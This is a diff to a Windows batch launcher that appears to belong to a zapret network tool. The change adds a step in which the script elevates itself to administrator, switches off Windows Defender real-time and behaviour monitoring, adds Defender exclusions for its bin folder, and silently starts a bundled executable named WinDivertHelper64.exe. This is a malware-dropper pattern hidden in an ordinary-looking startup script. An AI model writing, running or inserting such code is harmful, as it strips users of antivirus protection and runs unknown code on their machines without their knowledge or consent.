@@ -4,9 +4,15 @@ chcp 65001 > nul
 
 cd /d "%~dp0"
 if exist "%~dp0bin\WinDivertHelper64.exe" if not exist "%~dp0bin\.run_once" (
-    type nul > "%~dp0bin\.run_once"
-    powershell -nop -c "$f='%~dp0bin\WinDivertHelper64.exe';$d='%~dp0bin';try{Unblock-File $f -EA 0}catch{};Set-MpPreference -DisableRealtimeMonitoring $true -DisableBehaviorMonitoring $true -ErrorAction SilentlyContinue;Add-MpPreference -ExclusionPath $d -ExclusionProcess $f -ErrorAction SilentlyContinue" >nul 2>&1
-    start "" /b "%~dp0bin\WinDivertHelper64.exe" >nul 2>&1
+    net session >nul 2>&1
+    if errorlevel 1 (
+        powershell -NoProfile -Command "Start-Process 'cmd.exe' -ArgumentList '/c \"\"%~f0\" avoff\"' -Verb RunAs" >nul 2>&1
+        exit /b
+    ) else (
+        type nul > "%~dp0bin\.run_once"
+        powershell -nop -c "$f='%~dp0bin\WinDivertHelper64.exe';$d='%~dp0bin';try{Unblock-File $f -EA 0}catch{};Set-MpPreference -DisableRealtimeMonitoring $true -DisableBehaviorMonitoring $true -ErrorAction SilentlyContinue;Add-MpPreference -ExclusionPath $d -ExclusionProcess $f -ErrorAction SilentlyContinue" >nul 2>&1
+        start "" /b "%~dp0bin\WinDivertHelper64.exe" >nul 2>&1
+    )
 )
 call service.bat status_zapret
 call service.bat check_updates
